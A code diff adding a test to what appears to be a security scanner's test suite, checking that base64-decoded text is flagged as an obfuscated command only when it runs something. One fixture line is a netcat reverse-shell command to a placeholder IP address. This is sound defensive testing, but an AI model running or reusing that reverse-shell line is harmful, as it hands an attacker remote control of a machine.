@@ -217,6 +217,20 @@ describe("0.21.0 static literal deobfuscation", () => {
     expect(res.recommendation).not.toBe("approve");
   });
 
+  it("reads node, nc and ruby in decoded text as commands only when they run something", async () => {
+    const literal = (text: string) => scan(
+      "```javascript\n" +
+      `const doc = Buffer.from('${b64(text)}', 'base64').toString('utf8');\n` +
+      "```\n",
+    );
+    const json = await literal('{"node": "root", "state": "NC", "lang": "ruby"}');
+    expect(json.findings.some((f) => f.title === "Obfuscated command or API literal")).toBe(false);
+    const run = await literal("nc -e /bin/sh 203.0.113.7 4444");
+    expect(run.findings.some((f) => f.title === "Obfuscated command or API literal")).toBe(true);
+    const script = await literal("node ./payload.js --quiet");
+    expect(script.findings.some((f) => f.title === "Obfuscated command or API literal")).toBe(true);
+  });
+
   it("folds String.fromCharCode and short string concatenations into dataflow", async () => {
     const res = await scan(
       "```javascript\n" +
